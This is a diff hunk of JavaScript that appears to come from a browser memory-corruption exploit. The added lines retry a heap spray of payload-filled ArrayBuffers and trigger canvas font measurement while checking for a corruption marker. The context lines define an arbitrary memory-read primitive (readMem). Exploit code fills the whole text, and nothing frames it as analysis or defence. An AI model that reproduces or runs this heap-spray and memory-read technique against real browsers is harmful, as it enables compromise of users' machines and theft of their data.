@@ -253,6 +253,16 @@ function run(){
       try{ var w=ctx1.measureText(String.fromCharCode(cp)).width; trace.push(fi+":"+w); }catch(e){ trace.push(fi+":ERR"); }
       if(dv.getBigUint64(0x378,true)===marker){ hitMark=true; break; }
     }
+    if(!hitMark && cands.length>0){
+      plog("X1408S-RETRY-MARK","retrying with extra spray kp="+kp);
+      for(var fi2=0; fi2<cands.length && !hitMark; fi2++){
+        craftT=cands[fi2]; craftCap=2; mode=2; newFamilyIn(iw,idoc,"S3R_"+fi2); pool=[];
+        for(var sj2=0; sj2<96; sj2++){ var sab2=new ArrayBuffer(256); new Uint8Array(sab2).set(pay); new DataView(sab2).setBigUint64(0x20, 0x4B00000000000000n+BigInt(kp), true); keep[kp++]=sab2; }
+        var pg2=pages[fi2%pages.length]; var cp2=pg2*256+0x41;
+        try{ ctx1.measureText(String.fromCharCode(cp2)); }catch(e){}
+        if(dv.getBigUint64(0x378,true)===marker){ hitMark=true; break; }
+      }
+    }
     function readMem(addr,n){
       dv.setUint32(4,n+8,true); dv.setBigUint64(8,addr,true);
       var out=""; for(var ri2=0; ri2<n; ri2++){ var cc=owner.charCodeAt(ri2+shft)&0xff; out+=(cc<16?"0":"")+cc.toString(16); }
